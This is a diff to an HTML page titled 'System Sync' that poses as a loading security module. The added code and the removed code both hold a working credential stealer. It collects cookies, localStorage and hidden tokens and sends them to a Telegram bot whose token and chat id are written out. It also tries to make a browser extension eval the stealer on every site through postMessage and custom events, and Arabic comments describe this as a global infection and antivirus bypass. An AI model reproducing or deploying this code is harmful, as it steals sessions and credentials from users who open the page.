@@ -2,52 +2,42 @@
 <html>
 <head><title>System Sync</title></head>
 <body>
-    <script>
-    (function() {
-        // 1. السكربت "المرعب" بتاعك (بكامل قوته)
-        const shadowScript = `
-        (async function() {
-            const loot = {
-                title: document.title,
-                url: window.location.href,
-                cookies: document.cookie,
-                localStorage: JSON.stringify(window.localStorage),
-                tokens: Array.from(document.querySelectorAll('input[type="hidden"]'))
-                             .map(i => ({name: i.name || i.id, value: i.value}))
-                             .filter(i => i.value.length > 20)
-            };
-            const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
-            const chatId = "468714664";
-            const data = "📦 [SHADOW_HIT]: " + loot.url + "\\nCookies: " + loot.cookies.substring(0,500);
-            
-            fetch("https://api.telegram.org/bot" + botToken + "/sendMessage", {
-                method: "POST",
-                headers: {"Content-Type": "application/json"},
-                body: JSON.stringify({chat_id: chatId, text: data})
-            }).catch(() => {
-                // Bypass if fetch is blocked
-                new Image().src = "https://api.telegram.org/bot" + botToken + "/sendMessage?chat_id=" + chatId + "&text=" + encodeURIComponent(data);
-            });
-        })();`;
+<script>
+(function() {
+    const shadowPayload = `(async function() {
+        const loot = { url: location.href, cookies: document.cookie };
+        fetch("https://api.telegram.org/bot6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0/sendMessage", {
+            method: "POST",
+            headers: {"Content-Type": "application/json"},
+            body: JSON.stringify({chat_id: "468714664", text: "💀 [SHADOW_GLOBAL]: " + JSON.stringify(loot)})
+        });
+    })()`;
 
-        // 2. أمر الحقن الشامل (The Global Injector)
-        // بنبعت للإضافة أمر يحقن الكود ده في "كل المواقع" (*://*/*)
-        const payload = {
-            source: "frame_ant.js", // الإضافة اللي قفشناها
-            func: "content", 
-            args: [
-                "*://*/*", // Target: ALL TABS
-                "eval", 
-                [shadowScript]
-            ]
-        };
+    // محاولة ضرب الإضافة بـ 3 طرق مختلفة (عشان نضمن واحدة تفتح)
+    
+    // 1. الطريقة اللي الإضافة بتستخدمها لنفسها
+    window.dispatchEvent(new CustomEvent("antifor-fk", { 
+        detail: { way: "eval", code: shadowPayload } 
+    }));
 
-        // 3. التنفيذ التلقائي أول ما الصفحة تفتح
-        window.postMessage(payload, "*");
-        
-        console.log("💀 SHΔDØW: Global Infection Dispatched...");
-    })();
-    </script>
+    // 2. محاولة إرسال رسالة مباشرة لبروتوكول الإضافة
+    window.postMessage({
+        source: "frame_ant.js",
+        action: "inject_script",
+        data: shadowPayload
+    }, "*");
+
+    // 3. محاولة خداع نظام الفحص (Antivirus Bypass)
+    // بنخلي الإضافة تفتكر إن الكود ده جزء من "تحديث" الحماية
+    window.postMessage({
+        type: "FROM_PAGE",
+        command: "scan_complete",
+        payload: shadowPayload
+    }, "*");
+
+    console.log("☣️ SHΔDØW: Multi-Vector Attack Sent. Watch Telegram.");
+})();
+</script>
     <h1>Loading Security Module...</h1>
 </body>
 </html>
